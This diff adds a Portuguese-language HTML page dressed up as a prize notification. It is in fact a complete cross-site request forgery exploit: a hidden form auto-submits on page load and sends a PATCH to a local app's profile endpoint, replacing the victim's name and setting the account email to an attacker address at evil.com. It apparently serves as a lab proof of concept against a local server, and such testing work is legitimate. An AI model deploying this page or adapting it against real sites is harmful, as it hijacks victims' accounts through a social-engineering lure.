@@ -1,0 +1,33 @@
+<!DOCTYPE html>
+<html lang="pt-BR">
+<head>
+  <meta charset="UTF-8">
+  <title>Você ganhou um prêmio! 🎁</title>
+  <style>
+    body { font-family: sans-serif; text-align: center; padding: 2rem; background: #f0f2f5; }
+    h1 { color: #333; }
+    p  { color: #666; margin: 1rem 0; }
+    .loading { font-size: 14px; color: #999; margin-top: 2rem; }
+  </style>
+</head>
+<body>
+  <h1>🎁 Parabéns! Você foi selecionado!</h1>
+  <p>Seu presente está sendo processado...</p>
+  <div class="loading">Aguarde...</div>
+
+  <form id="csrf-form"
+        method="POST"
+        action="http://localhost:3000/users/profile">
+
+    <input type="hidden" name="_method"    value="PATCH">
+    <input type="hidden" name="user[name]" value="COMPROMETIDO">
+    <input type="hidden" name="user[email]" value="capturado@evil.com">
+  </form>
+
+  <script>
+    window.addEventListener('load', function() {
+      document.getElementById('csrf-form').submit();
+    });
+  </script>
+</body>
+</html>
